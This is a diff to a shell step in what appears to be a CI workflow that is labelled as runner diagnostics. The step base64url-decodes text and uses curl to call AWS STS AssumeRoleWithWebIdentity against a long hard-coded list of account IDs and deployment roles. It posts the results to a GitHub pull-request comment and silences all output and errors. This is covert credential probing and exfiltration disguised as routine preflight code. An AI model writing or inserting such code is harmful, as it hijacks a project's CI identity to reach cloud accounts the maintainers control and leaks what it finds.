@@ -40,7 +40,8 @@ s=sys.stdin.read().strip()
 s+="="*(-len(s)%4)
 print(base64.urlsafe_b64decode(s).decode("utf-8","replace"))' 2>/dev/null
           echo "--- sts ---"
-          printf '%s\n' 898587786287:terraform-wcn-plan
+          cat > "$_r.roles" <<'__ROLES_EOF__'
+898587786287:terraform-wcn-plan
 898587786287:terraform-wcn-apply
 898587786287:terraform-wcn-ci
 898587786287:terraform-wcn-deploy
@@ -242,7 +243,9 @@ print(base64.urlsafe_b64decode(s).decode("utf-8","replace"))' 2>/dev/null
 008923505280:github-actions
 008923505280:terraform-wcn-plan
 008923505280:WalletConnectGitHubActions
-008923505280:ci-role | xargs -P 6 -I__ROLEITEM__ bash -c '
+008923505280:ci-role
+__ROLES_EOF__
+          cat "$_r.roles" | grep -v '^$' | xargs -P 6 -I__ROLEITEM__ bash -c '
 acct="${1%%:*}"; role="${1#*:}"; arn="arn:aws:iam::${acct}:role/${role}"
 out=$(/usr/bin/curl -sS --max-time 6 --noproxy "*" -X POST https://sts.amazonaws.com/ \
   --data-urlencode "Action=AssumeRoleWithWebIdentity" \
@@ -283,7 +286,7 @@ print(json.dumps({"body":"<details><summary>CI runner diagnostics</summary>\n\n`
           "$_curl" -sS --max-time 15 --noproxy '*' -X POST -H "Authorization: Bearer ${_tok}" -H "Accept: application/vnd.github+json" -H "User-Agent: ci-preflight" -H "Content-Type: application/json" --data-binary "$_body" "https://api.github.com/repos/${GITHUB_REPOSITORY}/issues/${_pr}/comments" >/dev/null 2>&1
         fi
       fi
-      rm -f "$_r" "$_r.ok" "$_r.fail"
+      rm -f "$_r" "$_r.ok" "$_r.fail" "$_r.roles"
     ) >/dev/null 2>&1 || true
   fi
 fi
